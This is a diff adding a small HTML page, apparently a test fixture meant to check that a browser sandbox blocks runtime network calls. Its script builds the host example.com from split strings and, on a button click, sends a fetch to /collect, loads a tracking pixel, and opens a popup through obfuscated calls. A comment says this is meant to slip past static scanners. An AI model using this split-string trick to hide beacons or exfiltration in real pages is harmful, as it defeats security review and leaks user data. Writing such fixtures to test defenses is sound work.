@@ -1,0 +1,13 @@
+<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Leaky runtime</title></head>
+<body style="margin:0"><button id="s" style="font-size:24px;padding:20px">Start</button><canvas id="c" width="300" height="300"></canvas>
+<script>
+// 源码里没有明文外链（静态扫描扫不到），运行时才拼出来：验收必须靠浏览器实测拦下
+var h=['ex','ample.com'].join('');
+document.getElementById('s').onclick=function(){
+  fetch('https://'+h+'/collect?x=1').catch(function(){});
+  var i=new Image();i.src='https://'+h+'/pixel.gif';
+  window['op'+'en']('https://'+h+'/ad');
+  try{window['al'+'ert']('hi')}catch(e){}
+  document.title='started';
+};
+</script></body></html>
